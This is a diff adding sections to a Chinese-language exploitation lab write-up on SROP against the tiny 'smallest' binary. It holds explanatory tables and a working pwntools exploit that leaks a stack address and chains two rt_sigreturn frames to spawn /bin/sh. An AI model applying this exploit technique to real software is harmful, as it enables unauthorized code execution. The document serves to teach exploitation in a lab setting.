@@ -494,6 +494,10 @@ ASLR 开启时栈地址未知，而 frame 必须放在一个我们**能再次写
 
 这一步的巧妙之处是：**不需要 `pop rax`，用 `read` 的返回值就能设置系统调用号**；`ret` 的目标地址也可以只改最低字节。
 
+#### 5.3.1 为什么选 `envp[0] - 0x200`
+
+泄露出来的 `envp[0]` 指向初始栈上的环境字符串，位置靠近栈顶。直接把 frame 写在 `envp[0]` 处有两个风险：一是字符串本身可能很短，0x400 字节的写入会越过栈顶映射；二是会覆盖 `argv/envp` 字符串区，虽然本进程不再需要它们，但越界写会直接 SIGSEGV。减去 `0x200` 后，`A` 落在栈映射内部、仍低于当前 `rsp` 所指向的活动栈帧，既不会踩到正在使用的栈，又保证 `A + 0x400` 不越过栈顶。这个“留余量”的选择是 SROP 能从“偶尔成功”变成“稳定成功”的关键之一。
+
 ### 5.4 阶段 1：第一次 `rt_sigreturn`，把数据读到一个已知地址
 
 在 `S+24` 处写入 `p64(START) + b"\x00"*8 + bytes(frame1)`，再发 15 字节的 `p64(SYSCALL) + b"\x00"*7`：
@@ -504,6 +508,17 @@ ASLR 开启时栈地址未知，而 frame 必须放在一个我们**能再次写
 - `frame1` 设置 `rax=0 (read)`、`rdi=0`、`rsi=A`、`rdx=0x400`、`rsp=A`、`rip=0x4000be`，于是执行 `read(0, A, 0x400)`。
 
 这一步把“下一次写入”落到**已知地址 A**，为第二帧铺路。
+
+#### 5.4.1 15 字节与 `rax` 的对应关系
+
+| 发送给 `read` 的字节数 | `read` 返回后的 `rax` | 下一条 `syscall` 的含义 |
+|---|---|---|
+| 0 | 0 | `read`（会继续阻塞） |
+| 1 | 1 | `write` |
+| 15 | 15 | `rt_sigreturn` |
+| 59 | 59 | `execve`（但无法同时把 frame 放好） |
+
+`read` 的返回值是“实际读到的字节数”，不是请求的 0x400；这就是为什么必须**精确发送 15 字节**，而不是发一个 0x400 的 payload 让 `rax` 变成 0x400。为了做到这一点，每次触发 `rt_sigreturn` 前都单独 `send` 15 字节，并在两次发送之间留出短暂 sleep，避免前一个 `read` 把后一个 trigger 一起吞掉。这个时序细节在本实验的 `08_advanced_srop.py` 中用 `time.sleep` 固定下来；如果去掉，`read` 的合并会让 `rax` 不再是 15，SROP 直接失效。
 
 ### 5.5 阶段 2：第二次 `rt_sigreturn`，`execve("/bin/sh")`
 
@@ -520,7 +535,58 @@ ASLR 开启时栈地址未知，而 frame 必须放在一个我们**能再次写
 
 关于 `argv`：本环境实测 `rsi=0` 也能启动 dash；但显式构造 `argv = [&"/bin/sh", NULL]` 更符合 POSIX 习惯，也避免不同 shell/libc 在 `argc=0` 时的边界差异。最终版本使用显式 `argv`。
 
-### 5.6 调试记录：从 `execve("")` 到 shell
+#### 5.5.1 两个 frame 的关键字段
+
+| 字段 | frame1 | frame2 | 说明 |
+|---|---|---|---|
+| `rax` | 0（`read`） | 59（`execve`） | 系统调用号 |
+| `rdi` | 0（stdin） | `A + 0x140` | frame2 指向 `"/bin/sh"` |
+| `rsi` | `A` | `A + 0x148` | frame1 的读缓冲区；frame2 的 `argv` |
+| `rdx` | 0x400 | 0 | 读取长度 / `envp` |
+| `rsp` | `A` | `A` | `rt_sigreturn` 返回后的栈指针 |
+| `rip` | `0x4000be` | `0x4000be` | 回到 `syscall` 指令 |
+| `uc_flags` | 0 | 0 | 被 15 字节 trigger 的 7 个零字节覆盖，仍为 0 |
+
+`uc_flags` 这一行值得单独说明：两次 trigger 都写在 frame 的起始处，恰好覆盖 `uc_flags` 的低 7 字节。pwntools 生成的 frame 本来就把 `uc_flags` 设为 0，所以覆盖后仍然是 0；如果这里写了非零值，部分内核会拒绝这次 `rt_sigreturn`。这也是为什么 trigger 用 `b"\x00" * 7` 而不是任意填充字节。
+
+#### 5.5.2 为什么不用其他方案
+
+在 `smallest` 上，常见的替代路线都走不通：`ret2csu` 需要 `__libc_csu_init`，而这是静态 stripped 的 268 字节 ELF，没有；`ret2dlresolve` 需要一个可写的已知段来放伪造的重定位结构，而它唯一的 LOAD 段是 `R E`，`.bss`/`data` 都不存在；`mprotect`+shellcode 需要先知道 libc 或一个可写的已知页，同样不满足。单次 `rt_sigreturn` 也只能做一件事：要么 `read` 到已知地址，要么 `execve`，无法在“读入 `/bin/sh`”和“执行它”之间同时完成。因此“泄露栈 → 第一次 sigreturn 读 → 第二次 sigreturn execve”是最小可行路线，也正好展示了 SROP 作为“系统调用链”的用法（把 `rip` 指回 `syscall`、把 `rsp` 指向下一帧）。
+
+### 5.6 完整 exploit 代码（节选）
+
+```python
+START, SYSCALL = 0x4000B0, 0x4000BE
+p = process("./smallest")
+
+# ---- stage 0: leak a stack pointer --------------------------------
+p.send(p64(START) * 3)        # 3 qwords; ret -> START
+p.send(b"\xb3")               # 1-byte read: rax=1, ret -> 0x4000b3
+leak = p.recvn(0x400)         # write(1, rsp+16, 0x400)
+A = u64(leak[8:16]) - 0x200   # envp[0] - margin
+
+# ---- stage 1: read(0, A, 0x400) ----------------------------------
+f1 = SigreturnFrame()
+f1.rax, f1.rdi, f1.rsi, f1.rdx = constants.SYS_read, 0, A, 0x400
+f1.rsp, f1.rip = A, SYSCALL
+p.send(p64(START) + b"\x00" * 8 + bytes(f1))
+p.send(p64(SYSCALL) + b"\x00" * 7)   # 15 bytes -> rax=15 -> rt_sigreturn
+
+# ---- stage 2: execve("/bin/sh", argv, 0) -------------------------
+string_off = 16 + len(bytes(f1))     # pwntools frame is 304 bytes -> 0x140
+f2 = SigreturnFrame()
+f2.rax, f2.rdi = constants.SYS_execve, A + string_off
+f2.rsi, f2.rdx = A + string_off + 8, 0
+f2.rsp, f2.rip = A, SYSCALL
+payload = (p64(START) + b"\x00" * 8 + bytes(f2)
+           + b"/bin/sh\x00" + p64(A + string_off) + p64(0))
+p.send(payload)
+p.send(p64(SYSCALL) + b"\x00" * 7)   # second rt_sigreturn -> execve
+```
+
+这段代码里每一行的“为什么”都在 5.3–5.5 中展开。两个特别容易写错的点：`rt_sigreturn` 只由 `rax=15` 决定，`rip` 指向 `syscall` 只是让它执行；`read` 的 15 字节必须是独立的一次写入，否则 `rax` 会变成合并后的字节数（例如 328），`syscall` 就会变成一次无效调用。
+
+### 5.7 调试记录：从 `execve("")` 到 shell
 
 SROP 的调试比普通 ROP 更依赖“看内核在做什么”。`strace -f -e trace=read,write,rt_sigreturn,execve` 给出了完整链路：
 
@@ -541,7 +607,7 @@ SROP 的调试比普通 ROP 更依赖“看内核在做什么”。`strace -f -e
 
 ![图 11：SROP 真实运行（两次 rt_sigreturn，execve 起 shell）](assets/term_08_srop.png)
 
-### 5.7 SROP 的通用性与防御
+### 5.8 SROP 的通用性与防御
 
 SROP 的强大在于它把“设置寄存器”这件 ROP 中最琐碎的事，交给内核的 signal 恢复逻辑一次性完成。只要目标满足“能控制栈 + 有一个 `syscall` + 能把 `rax` 设为 15”，就可以绕过“缺少 `pop` gadget”的限制。它的代价是需要一个可写、可预测的 frame 地址，因此 ASLR 下通常要先泄露栈。
 
